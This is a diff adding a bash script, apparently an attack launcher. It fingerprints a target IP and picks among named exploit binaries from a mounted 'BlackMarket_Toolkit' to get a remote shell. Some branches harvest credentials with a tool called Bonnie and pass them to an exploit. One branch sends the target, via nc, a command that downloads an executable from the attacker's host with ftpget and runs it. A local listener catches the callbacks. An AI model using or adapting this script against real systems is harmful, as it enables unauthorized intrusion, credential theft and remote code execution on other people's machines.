@@ -1,0 +1,108 @@
+#!/usr/bin/env bash
+
+DIR="/opt/tools/BlackMarket_Toolkit_12_25"
+
+GETIP=$(ip -br a | awk '/eth1/ {print $3}' | sed 's/...$//')
+
+if [[ -d $DIR ]]; then
+		echo "Tools Mounted!"
+	else
+		while true; do
+			read -rep "Tools not Mounted! Do you want to mount?(y/n): " MOUNT
+			case "${MOUNT}" in
+				y|y) sudo mount /dev/sdc1
+					if [[ -d $DIR ]]; then
+						echo "Tools Successfully Mounted!"
+						exit
+					fi
+					;;
+				n|N) echo "Exiting"
+					exit 0
+					;;
+				*) echo "Invalid Selection!"
+			esac
+		done
+fi
+
+
+set_target(){
+	read -rep "Target IP: " TGTIP
+}
+
+
+silk_road(){
+	mapfile -t RESULTS < <($DIR/SilkRoad_x86_64 -t "${TGTIP}" | grep -A 10 "Results" | tr -d '-')
+}
+
+get_shell(){
+	payload=""
+	tool=$(echo ${RESULTS[5]} | awk '{print $1}')
+	case $tool in
+		Kelly) echo "its (probably) Kelly!"
+			sleep 1
+			sudo pkill ucs
+			echo "Starting UCS!" 
+			cd /home/user/jest/kelly
+			ucs -f a > $HOME/logs/ucs/ucs-kelly.log &
+			$DIR/Kelly_x86_64_gnu -t "${TGTIP}" -c ${GETIP} -f a
+			;;
+
+		James) echo "Its (probably) James! We need to use Bonnie to grab creds!"
+			sleep 1
+			user=$($DIR/Bonnie_x86_64_gnu -t "$TGTIP" | sed -n '5p' | sed s/:/' '/g | awk '{print $4}')
+			pass=$($DIR/Bonnie_x86_64_gnu -t "$TGTIP" | sed -n '5p' | sed s/:/' '/g | awk '{print $5}')
+			sudo pkill ucs
+			echo "Starting UCS!" 
+			cd /home/user/jest/james
+			ucs -m ftp -f a > $HOME/logs/ucs-james.log &
+			$DIR/James_x86_64_gnu -t "${TGTIP}" -u "${user}" --password "${pass}" -c ${GETIP} -f a
+			;;
+
+		Cassidy) echo "its (probably) Cassidy!"
+			sleep 1
+			sudo pkill ucs
+			echo "Starting UCS!" 
+			cd /home/user/jest/cassidy
+			ucs -f a > $HOME/logs/ucs/ucs-cassidy.log &
+			$DIR/Cassidy_x86_64_gnu -t "${TGTIP}" -c ${GETIP} -f a
+			;;
+
+		Dillinger) echo "its (probably) Dillinger!"
+			sleep 1
+			sudo pkill ucs
+			echo "Starting UCS!" 
+			cd /home/user/jest/dillinger
+			ucs -f a > $HOME/logs/ucs/ucs-dillinger.log &
+			$DIR/Dillinger_x86_64_gnu -t "${TGTIP}" -c ${GETIP} -f a
+			;;
+
+		Capelli) echo "its (probably) Capelli!"
+			sleep 1
+			sudo pkill ucs
+			echo "Starting UCS!" 
+			cd /home/user/jest/capelli
+			ucs -m ftp -f a > $HOME/logs/ucs/ucs-capelli.log &
+			$DIR/Capelli_x86_64_gnu -t "${TGTIP}" 
+			sleep 1
+			echo "cd /tmp && ftpget -P 53043 "${GETIP}" a a && chmod +x a && ./a" | nc -w 3 192.168.1.1 53043
+			;;
+
+		Clyde) echo "Its (probably) Clyde! We need to use Bonnie to grab creds!"
+			sleep 1
+			user=$($DIR/Bonnie_x86_64_gnu -t "$TGTIP" | sed -n '5p' | sed s/:/' '/g | awk '{print $4}')
+			pass=$($DIR/Bonnie_x86_64_gnu -t "$TGTIP" | sed -n '5p' | sed s/:/' '/g | awk '{print $5}')
+			sudo pkill ucs
+			echo "Starting UCS!" 
+			cd /home/user/jest/clyde
+			ucs -m ftp -f a > $HOME/logs/ucs-clyde.log &
+			$DIR/James_x86_64_gnu -t "${TGTIP}" -u "${user}" --password "${pass}" -c ${GETIP} -f a
+			;;
+
+	esac
+}
+
+
+
+set_target
+silk_road
+get_shell
